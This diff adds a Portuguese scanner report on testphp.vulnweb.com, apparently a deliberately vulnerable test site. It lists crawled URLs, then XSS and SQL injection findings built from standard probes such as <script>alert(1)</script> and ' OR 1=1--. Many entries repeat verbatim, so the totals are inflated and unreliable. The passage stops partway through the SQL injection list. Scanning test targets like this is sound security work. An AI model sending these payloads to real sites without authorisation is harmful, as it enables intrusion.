@@ -1,0 +1,1099 @@
+============================================================
+        RELATÓRIO DE SCANNER DE VULNERABILIDADES (Sqli + XSS)
+============================================================
+
+Data: 2026-02-07 15:36:15
+URL Alvo: http://testphp.vulnweb.com
+
+------------------------------------------------------------
+                      ENDPOINTS ENCONTRADOS
+------------------------------------------------------------
+
+Total de URLs encontradas: 58
+  - http://testphp.vulnweb.com
+  - http://testphp.vulnweb.com/index.php
+  - http://testphp.vulnweb.com/categories.php
+  - http://testphp.vulnweb.com/artists.php
+  - http://testphp.vulnweb.com/disclaimer.php
+  - http://testphp.vulnweb.com/cart.php
+  - http://testphp.vulnweb.com/guestbook.php
+  - http://testphp.vulnweb.com/AJAX/index.php
+  - http://testphp.vulnweb.com/login.php
+  - http://testphp.vulnweb.com/userinfo.php
+  - http://testphp.vulnweb.com/privacy.php
+  - http://testphp.vulnweb.com/Mod_Rewrite_Shop/
+  - http://testphp.vulnweb.com/hpp/
+  - http://testphp.vulnweb.com/listproducts.php?cat=1
+  - http://testphp.vulnweb.com/listproducts.php?cat=2
+  - http://testphp.vulnweb.com/listproducts.php?cat=3
+  - http://testphp.vulnweb.com/listproducts.php?cat=4
+  - http://testphp.vulnweb.com/artists.php?artist=1
+  - http://testphp.vulnweb.com/artists.php#
+  - http://testphp.vulnweb.com/artists.php?artist=2
+  - http://testphp.vulnweb.com/artists.php?artist=3
+  - http://testphp.vulnweb.com/AJAX/index.php#
+  - http://testphp.vulnweb.com/signup.php
+  - http://testphp.vulnweb.com/Mod_Rewrite_Shop/Details/network-attached-storage-dlink/1/
+  - http://testphp.vulnweb.com/Mod_Rewrite_Shop/Details/web-camera-a4tech/2/
+  - http://testphp.vulnweb.com/Mod_Rewrite_Shop/Details/color-printer/3/
+  - http://testphp.vulnweb.com/hpp/?pp=12
+  - http://testphp.vulnweb.com/product.php?pic=1
+  - http://testphp.vulnweb.com/showimage.php?file=./pictures/1.jpg
+  - http://testphp.vulnweb.com/listproducts.php?cat=1#
+  - http://testphp.vulnweb.com/product.php?pic=2
+  - http://testphp.vulnweb.com/showimage.php?file=./pictures/2.jpg
+  - http://testphp.vulnweb.com/product.php?pic=3
+  - http://testphp.vulnweb.com/showimage.php?file=./pictures/3.jpg
+  - http://testphp.vulnweb.com/product.php?pic=4
+  - http://testphp.vulnweb.com/showimage.php?file=./pictures/4.jpg
+  - http://testphp.vulnweb.com/product.php?pic=5
+  - http://testphp.vulnweb.com/showimage.php?file=./pictures/5.jpg
+  - http://testphp.vulnweb.com/product.php?pic=7
+  - http://testphp.vulnweb.com/showimage.php?file=./pictures/7.jpg
+  - http://testphp.vulnweb.com/product.php?pic=6
+  - http://testphp.vulnweb.com/showimage.php?file=./pictures/6.jpg
+  - http://testphp.vulnweb.com/listproducts.php?cat=2#
+  - http://testphp.vulnweb.com/listproducts.php?artist=1
+  - http://testphp.vulnweb.com/artists.php?artist=1#
+  - http://testphp.vulnweb.com/listproducts.php?artist=2
+  - http://testphp.vulnweb.com/artists.php?artist=2#
+  - http://testphp.vulnweb.com/listproducts.php?artist=3
+  - http://testphp.vulnweb.com/artists.php?artist=3#
+  - http://testphp.vulnweb.com/Mod_Rewrite_Shop/BuyProduct-1/
+  - http://testphp.vulnweb.com/Mod_Rewrite_Shop/RateProduct-1.html
+  - http://testphp.vulnweb.com/Mod_Rewrite_Shop/BuyProduct-2/
+  - http://testphp.vulnweb.com/Mod_Rewrite_Shop/RateProduct-2.html
+  - http://testphp.vulnweb.com/Mod_Rewrite_Shop/BuyProduct-3/
+  - http://testphp.vulnweb.com/Mod_Rewrite_Shop/RateProduct-3.html
+  - http://testphp.vulnweb.com/hpp/params.php?p=valid&pp=12
+  - http://testphp.vulnweb.com/listproducts.php?artist=1#
+  - http://testphp.vulnweb.com/listproducts.php?artist=2#
+
+------------------------------------------------------------
+                         RESULTADOS
+------------------------------------------------------------
+
+[XSS] Possíveis vulnerabilidades encontradas: 102
+  1. URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: cat
+     Payload: <script>alert(1)</script>
+
+  2. URL: http://testphp.vulnweb.com/listproducts.php?cat=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: cat
+     Payload: "><script>alert(1)</script>
+
+  3. URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: cat
+     Payload: <img src=x onerror=alert(1)>
+
+  4. URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: cat
+     Payload: <script>alert(1)</script>
+
+  5. URL: http://testphp.vulnweb.com/listproducts.php?cat=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: cat
+     Payload: "><script>alert(1)</script>
+
+  6. URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: cat
+     Payload: <img src=x onerror=alert(1)>
+
+  7. URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: cat
+     Payload: <script>alert(1)</script>
+
+  8. URL: http://testphp.vulnweb.com/listproducts.php?cat=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: cat
+     Payload: "><script>alert(1)</script>
+
+  9. URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: cat
+     Payload: <img src=x onerror=alert(1)>
+
+  10. URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: cat
+     Payload: <script>alert(1)</script>
+
+  11. URL: http://testphp.vulnweb.com/listproducts.php?cat=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: cat
+     Payload: "><script>alert(1)</script>
+
+  12. URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: cat
+     Payload: <img src=x onerror=alert(1)>
+
+  13. URL: http://testphp.vulnweb.com/artists.php?artist=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: <script>alert(1)</script>
+
+  14. URL: http://testphp.vulnweb.com/artists.php?artist=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: "><script>alert(1)</script>
+
+  15. URL: http://testphp.vulnweb.com/artists.php?artist=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: artist
+     Payload: <img src=x onerror=alert(1)>
+
+  16. URL: http://testphp.vulnweb.com/artists.php?artist=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: <script>alert(1)</script>
+
+  17. URL: http://testphp.vulnweb.com/artists.php?artist=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: "><script>alert(1)</script>
+
+  18. URL: http://testphp.vulnweb.com/artists.php?artist=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: artist
+     Payload: <img src=x onerror=alert(1)>
+
+  19. URL: http://testphp.vulnweb.com/artists.php?artist=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: <script>alert(1)</script>
+
+  20. URL: http://testphp.vulnweb.com/artists.php?artist=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: "><script>alert(1)</script>
+
+  21. URL: http://testphp.vulnweb.com/artists.php?artist=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: artist
+     Payload: <img src=x onerror=alert(1)>
+
+  22. URL: http://testphp.vulnweb.com/hpp/?pp=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pp
+     Payload: <script>alert(1)</script>
+
+  23. URL: http://testphp.vulnweb.com/hpp/?pp=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pp
+     Payload: "><script>alert(1)</script>
+
+  24. URL: http://testphp.vulnweb.com/hpp/?pp=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: pp
+     Payload: <img src=x onerror=alert(1)>
+
+  25. URL: http://testphp.vulnweb.com/product.php?pic=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pic
+     Payload: <script>alert(1)</script>
+
+  26. URL: http://testphp.vulnweb.com/product.php?pic=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pic
+     Payload: "><script>alert(1)</script>
+
+  27. URL: http://testphp.vulnweb.com/product.php?pic=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: pic
+     Payload: <img src=x onerror=alert(1)>
+
+  28. URL: http://testphp.vulnweb.com/showimage.php?file=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: file
+     Payload: <script>alert(1)</script>
+
+  29. URL: http://testphp.vulnweb.com/showimage.php?file=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: file
+     Payload: "><script>alert(1)</script>
+
+  30. URL: http://testphp.vulnweb.com/showimage.php?file=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: file
+     Payload: <img src=x onerror=alert(1)>
+
+  31. URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: cat
+     Payload: <script>alert(1)</script>
+
+  32. URL: http://testphp.vulnweb.com/listproducts.php?cat=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: cat
+     Payload: "><script>alert(1)</script>
+
+  33. URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: cat
+     Payload: <img src=x onerror=alert(1)>
+
+  34. URL: http://testphp.vulnweb.com/product.php?pic=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pic
+     Payload: <script>alert(1)</script>
+
+  35. URL: http://testphp.vulnweb.com/product.php?pic=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pic
+     Payload: "><script>alert(1)</script>
+
+  36. URL: http://testphp.vulnweb.com/product.php?pic=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: pic
+     Payload: <img src=x onerror=alert(1)>
+
+  37. URL: http://testphp.vulnweb.com/showimage.php?file=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: file
+     Payload: <script>alert(1)</script>
+
+  38. URL: http://testphp.vulnweb.com/showimage.php?file=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: file
+     Payload: "><script>alert(1)</script>
+
+  39. URL: http://testphp.vulnweb.com/showimage.php?file=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: file
+     Payload: <img src=x onerror=alert(1)>
+
+  40. URL: http://testphp.vulnweb.com/product.php?pic=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pic
+     Payload: <script>alert(1)</script>
+
+  41. URL: http://testphp.vulnweb.com/product.php?pic=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pic
+     Payload: "><script>alert(1)</script>
+
+  42. URL: http://testphp.vulnweb.com/product.php?pic=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: pic
+     Payload: <img src=x onerror=alert(1)>
+
+  43. URL: http://testphp.vulnweb.com/showimage.php?file=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: file
+     Payload: <script>alert(1)</script>
+
+  44. URL: http://testphp.vulnweb.com/showimage.php?file=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: file
+     Payload: "><script>alert(1)</script>
+
+  45. URL: http://testphp.vulnweb.com/showimage.php?file=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: file
+     Payload: <img src=x onerror=alert(1)>
+
+  46. URL: http://testphp.vulnweb.com/product.php?pic=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pic
+     Payload: <script>alert(1)</script>
+
+  47. URL: http://testphp.vulnweb.com/product.php?pic=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pic
+     Payload: "><script>alert(1)</script>
+
+  48. URL: http://testphp.vulnweb.com/product.php?pic=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: pic
+     Payload: <img src=x onerror=alert(1)>
+
+  49. URL: http://testphp.vulnweb.com/showimage.php?file=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: file
+     Payload: <script>alert(1)</script>
+
+  50. URL: http://testphp.vulnweb.com/showimage.php?file=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: file
+     Payload: "><script>alert(1)</script>
+
+  51. URL: http://testphp.vulnweb.com/showimage.php?file=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: file
+     Payload: <img src=x onerror=alert(1)>
+
+  52. URL: http://testphp.vulnweb.com/product.php?pic=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pic
+     Payload: <script>alert(1)</script>
+
+  53. URL: http://testphp.vulnweb.com/product.php?pic=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pic
+     Payload: "><script>alert(1)</script>
+
+  54. URL: http://testphp.vulnweb.com/product.php?pic=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: pic
+     Payload: <img src=x onerror=alert(1)>
+
+  55. URL: http://testphp.vulnweb.com/showimage.php?file=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: file
+     Payload: <script>alert(1)</script>
+
+  56. URL: http://testphp.vulnweb.com/showimage.php?file=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: file
+     Payload: "><script>alert(1)</script>
+
+  57. URL: http://testphp.vulnweb.com/showimage.php?file=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: file
+     Payload: <img src=x onerror=alert(1)>
+
+  58. URL: http://testphp.vulnweb.com/product.php?pic=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pic
+     Payload: <script>alert(1)</script>
+
+  59. URL: http://testphp.vulnweb.com/product.php?pic=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pic
+     Payload: "><script>alert(1)</script>
+
+  60. URL: http://testphp.vulnweb.com/product.php?pic=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: pic
+     Payload: <img src=x onerror=alert(1)>
+
+  61. URL: http://testphp.vulnweb.com/showimage.php?file=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: file
+     Payload: <script>alert(1)</script>
+
+  62. URL: http://testphp.vulnweb.com/showimage.php?file=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: file
+     Payload: "><script>alert(1)</script>
+
+  63. URL: http://testphp.vulnweb.com/showimage.php?file=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: file
+     Payload: <img src=x onerror=alert(1)>
+
+  64. URL: http://testphp.vulnweb.com/product.php?pic=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pic
+     Payload: <script>alert(1)</script>
+
+  65. URL: http://testphp.vulnweb.com/product.php?pic=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pic
+     Payload: "><script>alert(1)</script>
+
+  66. URL: http://testphp.vulnweb.com/product.php?pic=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: pic
+     Payload: <img src=x onerror=alert(1)>
+
+  67. URL: http://testphp.vulnweb.com/showimage.php?file=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: file
+     Payload: <script>alert(1)</script>
+
+  68. URL: http://testphp.vulnweb.com/showimage.php?file=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: file
+     Payload: "><script>alert(1)</script>
+
+  69. URL: http://testphp.vulnweb.com/showimage.php?file=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: file
+     Payload: <img src=x onerror=alert(1)>
+
+  70. URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: cat
+     Payload: <script>alert(1)</script>
+
+  71. URL: http://testphp.vulnweb.com/listproducts.php?cat=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: cat
+     Payload: "><script>alert(1)</script>
+
+  72. URL: http://testphp.vulnweb.com/listproducts.php?cat=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: cat
+     Payload: <img src=x onerror=alert(1)>
+
+  73. URL: http://testphp.vulnweb.com/listproducts.php?artist=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: <script>alert(1)</script>
+
+  74. URL: http://testphp.vulnweb.com/listproducts.php?artist=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: "><script>alert(1)</script>
+
+  75. URL: http://testphp.vulnweb.com/listproducts.php?artist=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: artist
+     Payload: <img src=x onerror=alert(1)>
+
+  76. URL: http://testphp.vulnweb.com/artists.php?artist=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: <script>alert(1)</script>
+
+  77. URL: http://testphp.vulnweb.com/artists.php?artist=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: "><script>alert(1)</script>
+
+  78. URL: http://testphp.vulnweb.com/artists.php?artist=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: artist
+     Payload: <img src=x onerror=alert(1)>
+
+  79. URL: http://testphp.vulnweb.com/listproducts.php?artist=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: <script>alert(1)</script>
+
+  80. URL: http://testphp.vulnweb.com/listproducts.php?artist=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: "><script>alert(1)</script>
+
+  81. URL: http://testphp.vulnweb.com/listproducts.php?artist=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: artist
+     Payload: <img src=x onerror=alert(1)>
+
+  82. URL: http://testphp.vulnweb.com/artists.php?artist=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: <script>alert(1)</script>
+
+  83. URL: http://testphp.vulnweb.com/artists.php?artist=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: "><script>alert(1)</script>
+
+  84. URL: http://testphp.vulnweb.com/artists.php?artist=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: artist
+     Payload: <img src=x onerror=alert(1)>
+
+  85. URL: http://testphp.vulnweb.com/listproducts.php?artist=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: <script>alert(1)</script>
+
+  86. URL: http://testphp.vulnweb.com/listproducts.php?artist=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: "><script>alert(1)</script>
+
+  87. URL: http://testphp.vulnweb.com/listproducts.php?artist=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: artist
+     Payload: <img src=x onerror=alert(1)>
+
+  88. URL: http://testphp.vulnweb.com/artists.php?artist=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: <script>alert(1)</script>
+
+  89. URL: http://testphp.vulnweb.com/artists.php?artist=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: "><script>alert(1)</script>
+
+  90. URL: http://testphp.vulnweb.com/artists.php?artist=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: artist
+     Payload: <img src=x onerror=alert(1)>
+
+  91. URL: http://testphp.vulnweb.com/hpp/params.php?p=%3Cscript%3Ealert%281%29%3C%2Fscript%3E&pp=1
+     Parâmetro: p
+     Payload: <script>alert(1)</script>
+
+  92. URL: http://testphp.vulnweb.com/hpp/params.php?p=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E&pp=1
+     Parâmetro: p
+     Payload: "><script>alert(1)</script>
+
+  93. URL: http://testphp.vulnweb.com/hpp/params.php?p=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E&pp=1
+     Parâmetro: p
+     Payload: <img src=x onerror=alert(1)>
+
+  94. URL: http://testphp.vulnweb.com/hpp/params.php?p=1&pp=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pp
+     Payload: <script>alert(1)</script>
+
+  95. URL: http://testphp.vulnweb.com/hpp/params.php?p=1&pp=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: pp
+     Payload: "><script>alert(1)</script>
+
+  96. URL: http://testphp.vulnweb.com/hpp/params.php?p=1&pp=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: pp
+     Payload: <img src=x onerror=alert(1)>
+
+  97. URL: http://testphp.vulnweb.com/listproducts.php?artist=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: <script>alert(1)</script>
+
+  98. URL: http://testphp.vulnweb.com/listproducts.php?artist=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: "><script>alert(1)</script>
+
+  99. URL: http://testphp.vulnweb.com/listproducts.php?artist=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: artist
+     Payload: <img src=x onerror=alert(1)>
+
+  100. URL: http://testphp.vulnweb.com/listproducts.php?artist=%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: <script>alert(1)</script>
+
+  101. URL: http://testphp.vulnweb.com/listproducts.php?artist=%22%3E%3Cscript%3Ealert%281%29%3C%2Fscript%3E
+     Parâmetro: artist
+     Payload: "><script>alert(1)</script>
+
+  102. URL: http://testphp.vulnweb.com/listproducts.php?artist=%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E
+     Parâmetro: artist
+     Payload: <img src=x onerror=alert(1)>
+
+
+[SQL Injection] Possíveis vulnerabilidades encontradas: 121
+  1. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27
+     Parâmetro: cat
+     Payload: '
+     Diferença de resposta: 5740
+
+  2. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+%271%27%3D%271
+     Parâmetro: cat
+     Payload: ' OR '1'='1
+     Diferença de resposta: 5736
+
+  3. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+1%3D1--
+     Parâmetro: cat
+     Payload: ' OR 1=1--
+     Diferença de resposta: 5731
+
+  4. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+%271%27%3D%271%27--
+     Parâmetro: cat
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 5733
+
+  5. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+1%3D1%23
+     Parâmetro: cat
+     Payload: ' OR 1=1#
+     Diferença de resposta: 5732
+
+  6. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27
+     Parâmetro: cat
+     Payload: '
+     Diferença de resposta: 5740
+
+  7. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+%271%27%3D%271
+     Parâmetro: cat
+     Payload: ' OR '1'='1
+     Diferença de resposta: 5736
+
+  8. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+1%3D1--
+     Parâmetro: cat
+     Payload: ' OR 1=1--
+     Diferença de resposta: 5731
+
+  9. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+%271%27%3D%271%27--
+     Parâmetro: cat
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 5733
+
+  10. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+1%3D1%23
+     Parâmetro: cat
+     Payload: ' OR 1=1#
+     Diferença de resposta: 5732
+
+  11. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27
+     Parâmetro: cat
+     Payload: '
+     Diferença de resposta: 5740
+
+  12. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+%271%27%3D%271
+     Parâmetro: cat
+     Payload: ' OR '1'='1
+     Diferença de resposta: 5736
+
+  13. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+1%3D1--
+     Parâmetro: cat
+     Payload: ' OR 1=1--
+     Diferença de resposta: 5731
+
+  14. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+%271%27%3D%271%27--
+     Parâmetro: cat
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 5733
+
+  15. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+1%3D1%23
+     Parâmetro: cat
+     Payload: ' OR 1=1#
+     Diferença de resposta: 5732
+
+  16. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27
+     Parâmetro: cat
+     Payload: '
+     Diferença de resposta: 5740
+
+  17. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+%271%27%3D%271
+     Parâmetro: cat
+     Payload: ' OR '1'='1
+     Diferença de resposta: 5736
+
+  18. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+1%3D1--
+     Parâmetro: cat
+     Payload: ' OR 1=1--
+     Diferença de resposta: 5731
+
+  19. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+%271%27%3D%271%27--
+     Parâmetro: cat
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 5733
+
+  20. URL: http://testphp.vulnweb.com/listproducts.php?cat=%27+OR+1%3D1%23
+     Parâmetro: cat
+     Payload: ' OR 1=1#
+     Diferença de resposta: 5732
+
+  21. URL: http://testphp.vulnweb.com/artists.php?artist=%27
+     Parâmetro: artist
+     Payload: '
+     Diferença de resposta: 4077
+
+  22. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+%271%27%3D%271
+     Parâmetro: artist
+     Payload: ' OR '1'='1
+     Diferença de resposta: 4073
+
+  23. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+1%3D1--
+     Parâmetro: artist
+     Payload: ' OR 1=1--
+     Diferença de resposta: 4068
+
+  24. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+%271%27%3D%271%27--
+     Parâmetro: artist
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 4070
+
+  25. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+1%3D1%23
+     Parâmetro: artist
+     Payload: ' OR 1=1#
+     Diferença de resposta: 4069
+
+  26. URL: http://testphp.vulnweb.com/artists.php?artist=%27
+     Parâmetro: artist
+     Payload: '
+     Diferença de resposta: 4077
+
+  27. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+%271%27%3D%271
+     Parâmetro: artist
+     Payload: ' OR '1'='1
+     Diferença de resposta: 4073
+
+  28. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+1%3D1--
+     Parâmetro: artist
+     Payload: ' OR 1=1--
+     Diferença de resposta: 4068
+
+  29. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+%271%27%3D%271%27--
+     Parâmetro: artist
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 4070
+
+  30. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+1%3D1%23
+     Parâmetro: artist
+     Payload: ' OR 1=1#
+     Diferença de resposta: 4069
+
+  31. URL: http://testphp.vulnweb.com/artists.php?artist=%27
+     Parâmetro: artist
+     Payload: '
+     Diferença de resposta: 4077
+
+  32. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+%271%27%3D%271
+     Parâmetro: artist
+     Payload: ' OR '1'='1
+     Diferença de resposta: 4073
+
+  33. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+1%3D1--
+     Parâmetro: artist
+     Payload: ' OR 1=1--
+     Diferença de resposta: 4068
+
+  34. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+%271%27%3D%271%27--
+     Parâmetro: artist
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 4070
+
+  35. URL: http://testphp.vulnweb.com/artists.php?artist=%27+OR+1%3D1%23
+     Parâmetro: artist
+     Payload: ' OR 1=1#
+     Diferença de resposta: 4069
+
+  36. URL: http://testphp.vulnweb.com/hpp/?pp=%27+OR+%271%27%3D%271%27--
+     Parâmetro: pp
+     Payload: ' OR '1'='1'--
+     Diferença de resposta: 51
+
+  37. URL: http://testphp.vulnweb.com/product.php?pic=%27
+     Parâmetro: pic
+     Payload: '
+     Diferença de resposta: 3931
+
+  38. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+%271%27%3D%271
+     Parâmetro: pic
+     Payload: ' OR '1'='1
+     Diferença de resposta: 3927
+
+  39. URL: http://testphp.vulnweb.com/product.php?pic=%27+OR+1%3D1--
